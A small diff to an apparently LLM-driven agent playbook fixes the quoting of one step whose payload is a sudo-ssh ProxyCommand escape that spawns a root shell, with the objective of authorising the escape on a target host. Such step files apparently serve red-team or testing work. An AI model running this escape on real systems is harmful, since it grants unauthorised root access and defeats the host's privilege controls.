@@ -18,7 +18,7 @@ steps:
   - tool: bash
     params:
       handoff: planner
-      payload: 'ssh sudo escape: sudo ssh -o ProxyCommand="/bin/sh -c 'exec /bin/sh 0<&2 1>&2'" localhost'
+      payload: "ssh sudo escape: sudo ssh -o ProxyCommand=\"/bin/sh -c 'exec /bin/sh 0<&2 1>&2'\" localhost"
       inverse: 'exit shell'
       objective: 'Authorize ssh sudo escape on {host}.'
     needs_llm: true
